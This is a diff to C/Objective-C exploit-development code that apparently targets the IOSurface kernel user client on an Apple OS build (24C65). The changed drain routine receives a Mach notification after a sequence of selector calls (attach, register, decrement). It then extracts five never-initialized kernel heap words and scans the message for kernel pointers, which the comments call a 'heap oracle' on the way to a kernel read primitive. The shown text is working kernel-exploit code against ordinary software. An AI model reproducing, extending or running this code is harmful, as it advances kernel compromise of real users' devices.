@@ -82,7 +82,7 @@ typedef void (*p199_rel_t)(CFTypeRef);
 typedef void (*p199_ucv_t)(CFTypeRef);
 typedef int  (*p199_ucg_t)(CFTypeRef);
 
-#define P199_BUILD      @"p199-dangling-owner-v5-attach-sel15"
+#define P199_BUILD      @"p199-dangling-owner-v5b-msglayout"
 #define P199_N_DANGLE   8
 #define P199_CHURN      64
 
@@ -140,31 +140,46 @@ static kern_return_t p199_regshape(io_obj_t c, uint32_t sel, const p199_in24_t *
 static kern_return_t p199_reg(io_obj_t c, uint32_t sel, const p199_in24_t *in, mach_port_t wp) {
     return p199_regshape(c, sel, in, 1, wp, YES);   /* v2: with send right */
 }
-/* drain one message from the wake port (300ms) — returns bytes or 0.
-   v5: also captures msgh_id and scans the body for kernel-band qwords —
-   the fanout message carries the node's record words (five of which are
-   NEVER initialized by the register path: node+0x18..+0x48), so a band
-   hit in the body is the uninit-words heap oracle (external xref §109 #5). */
-static mach_msg_size_t p199_drain(mach_port_t wp, uint32_t *idOut, int *bandOut, uint64_t *firstBandQ) {
+/* v5.1: the RE-VERIFIED message layout (IOSURFACE_UC_SELECTOR_TABLE_24C65.md,
+   INDEPENDENT VERIFICATION section): msgh_id 0x35, msgh_bits 0x13; the
+   64-bit record path copies 7 raw qwords to msg+0x30..0x68 ({in0, key,
+   G1..G5, in2}), a 32-bit result word at msg+0x68, then {key, surface_id}
+   at msg+0x6c. The FIVE never-initialized words G1..G5 sit raw at
+   msg+0x40..0x68 = body[0x28..0x50] — the uninit-words heap oracle.
+   msgh_size (0x80 vs 0x54) discriminates the 64/32-bit layouts. */
+typedef struct {
+    uint32_t msgh_id, msgh_size;
+    int band; uint64_t firstBand;
+    uint64_t g[5];      /* G1..G5 — never initialized by the register path */
+    uint64_t echo[2];   /* {key, surface_id} from the fanout args */
+    int haveEcho;
+} p199_msg_t;
+static BOOL p199_drain(mach_port_t wp, p199_msg_t *out) {
     struct { mach_msg_header_t h; uint8_t body[256]; } msg;
     memset(&msg, 0, sizeof msg);
+    memset(out, 0, sizeof *out);
     msg.h.msgh_local_port = wp;
     msg.h.msgh_size = sizeof msg;
     kern_return_t kr = mach_msg(&msg.h, MACH_RCV_MSG | MACH_RCV_TIMEOUT, 0, sizeof msg,
                                 wp, 300, MACH_PORT_NULL);
-    if (kr != KERN_SUCCESS) return 0;
-    if (idOut) *idOut = msg.h.msgh_id;
-    if (bandOut && firstBandQ) {
-        const uint64_t *qs = (const uint64_t *)msg.body;
-        for (size_t i = 0; i < sizeof msg.body / 8; i++) {
-            uint64_t q = qs[i], hi = q >> 32;
-            if (hi == 0xfffffe00 || (hi >= 0xffffffe0 && hi <= 0xffffffee) || (q >> 36) == 0xfffffff) {
-                if (!*bandOut) *firstBandQ = q;
-                (*bandOut)++;
-            }
+    if (kr != KERN_SUCCESS) return NO;
+    out->msgh_id = msg.h.msgh_id;
+    out->msgh_size = msg.h.msgh_size;
+    const uint64_t *qs = (const uint64_t *)msg.body;
+    for (size_t i = 0; i < sizeof msg.body / 8; i++) {
+        uint64_t q = qs[i], hi = q >> 32;
+        if (hi == 0xfffffe00 || (hi >= 0xffffffe0 && hi <= 0xffffffee) || (q >> 36) == 0xfffffff) {
+            if (!out->band) out->firstBand = q;
+            out->band++;
         }
     }
-    return msg.h.msgh_size;
+    for (int i = 0; i < 5; i++) out->g[i] = qs[(0x28 + i * 8) / 8];   /* msg+0x40..0x68 */
+    if (out->msgh_size >= 0x64) {
+        out->echo[0] = qs[0x54 / 8];                                   /* msg+0x6c: key */
+        out->echo[1] = qs[0x5c / 8];                                   /* msg+0x74: sid */
+        out->haveEcho = 1;
+    }
+    return YES;
 }
 static CFTypeRef p199_mk_surf(void) {
     int32_t w = 64, h = 64;
@@ -355,33 +370,42 @@ static CFTypeRef p199_mk_surf(void) {
                                      : (kern_return_t)0xe00002c7;
         O([NSString stringWithFormat:@"[A] sel-15 {sid=%u, 0} -> kr=%#x (the decrement -> became-unused "
                                     @"-> fanout to EVERY registered node)", sid, (unsigned)kr15]);
-        int got = 0; uint32_t mid = 0; int band = 0; uint64_t bandQ = 0;
-        for (int i = 0; i < 10 && !got; i++) got = p199_drain(wp, &mid, &band, &bandQ) ? 1 : 0;
+        p199_msg_t m = {0};
+        int got = 0;
+        for (int i = 0; i < 10 && !got; i++) got = p199_drain(wp, &m);
         if (got) {
-            O([NSString stringWithFormat:@"=== CLEAN-FANOUT RECEIPT: notification received on the wake "
-                                      @"port — msgh_id=0x%x — the notify machinery end-to-end on 24C65 "
-                                      @"(sel-4 attach -> sel-17 register -> sel-15 decrement -> fanout "
-                                      @"-> node port). EXPECTED msgh_id 0x35. ===", (unsigned)mid]);
+            O([NSString stringWithFormat:@"=== CLEAN-FANOUT RECEIPT: msgh_id=0x%x msgh_size=0x%x (%@ record "
+                                      @"layout) — sel-4 attach -> sel-17 register -> sel-15 decrement -> "
+                                      @"fanout -> node port, end-to-end on 24C65. EXPECTED id 0x35. ===",
+               (unsigned)m.msgh_id, (unsigned)m.msgh_size,
+               m.msgh_size >= 0x80 ? @"64-bit" : @"32-bit"]);
             [[P007Board shared] recordReceipt:@"fanout_receipt"
-                                      detail:[NSString stringWithFormat:@"sel-15 decrement delivered msgh_id 0x%x to a registered sel-17 node (attach+register+decrement recipe)", (unsigned)mid]
+                                      detail:[NSString stringWithFormat:@"sel-15 decrement delivered msgh_id 0x%x (size 0x%x) to a registered sel-17 node", (unsigned)m.msgh_id, (unsigned)m.msgh_size]
                                      artifact:@"p199_dangling_log.txt"
                                       source:@"p199"];
-            /* the uninit-words oracle: the record words node+0x18..+0x48 are
-               never initialized by the register path; a kernel-band qword in
-               the body = heap disclosure through the notification itself. */
-            O([NSString stringWithFormat:@"[A] message-body kernel-band qwords=%d first=0x%016llx — "
-                                        @"band>0 = the uninit-record-words heap oracle (xref §109 #5); "
-                                        @"hasKread stays NO until the kread32 gate.",
-               band, (unsigned long long)bandQ]);
-            if (band > 0) {
+            if (m.haveEcho)
+                O([NSString stringWithFormat:@"[A] echo {key=0x%llx, sid=%llu} — key 0x1991/2/3 = OUR node "
+                                            @"confirmed by the fanout args",
+                   (unsigned long long)m.echo[0], (unsigned long long)m.echo[1]]);
+            O([NSString stringWithFormat:@"[A] G-words (never initialized by the register path; message "
+                                        @"offsets 0x40..0x68): 0x%016llx 0x%016llx 0x%016llx 0x%016llx "
+                                        @"0x%016llx",
+               (unsigned long long)m.g[0], (unsigned long long)m.g[1], (unsigned long long)m.g[2],
+               (unsigned long long)m.g[3], (unsigned long long)m.g[4]]);
+            O([NSString stringWithFormat:@"[A] kernel-band qwords in body=%d first=0x%016llx — band>0 = the "
+                                        @"uninit-record-words heap oracle (xref §109 #5); hasKread stays "
+                                        @"NO until the kread32 gate.",
+               m.band, (unsigned long long)m.firstBand]);
+            if (m.band > 0) {
                 [[P007Board shared] recordReceipt:@"uninit_record_words_oracle"
-                                          detail:[NSString stringWithFormat:@"fanout message body carries kernel-band qwords (first=0x%llx)", (unsigned long long)bandQ]
+                                          detail:[NSString stringWithFormat:@"fanout message body carries kernel-band qwords (first=0x%llx)", (unsigned long long)m.firstBand]
                                          artifact:@"p199_dangling_log.txt"
                                           source:@"p199"];
             }
         } else {
-            O(@"[A] no notification within 3s of the sel-15 decrement — decode next: sel-4 kr, sel-15 kr, "
-              @"and whether the register sweep's node survived (see dereg krs below)");
+            O(@"[A] no notification within 3s of the sel-15 decrement — decode order: sel-4 kr above (the "
+              @"RE precondition: the surface MUST be attached on this connection before sel-15 or it "
+              @"errors before any trigger), the sel-15 kr above, and the dereg krs below");
         }
         sRel(s);
         /* v4: dereg SHAPE SWEEP — sel-18 (remove-by-key) returned 2c2 on the
